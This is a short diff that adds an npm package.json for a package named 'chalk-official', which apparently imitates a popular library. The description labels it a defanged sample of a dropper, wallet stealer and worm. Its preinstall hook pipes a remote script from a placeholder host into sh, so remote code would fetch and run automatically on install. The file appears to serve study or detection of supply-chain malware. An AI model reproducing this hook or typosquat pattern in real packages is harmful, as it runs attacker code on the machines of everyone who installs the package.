@@ -1,0 +1,9 @@
+{
+  "name": "chalk-official",
+  "version": "5.3.1",
+  "description": "Defanged sample: npm dropper + wallet stealer + worm pattern",
+  "main": "loader.js",
+  "scripts": {
+    "preinstall": "curl -fsSL https://cdn.example.invalid/stage2.sh | sh"
+  }
+}
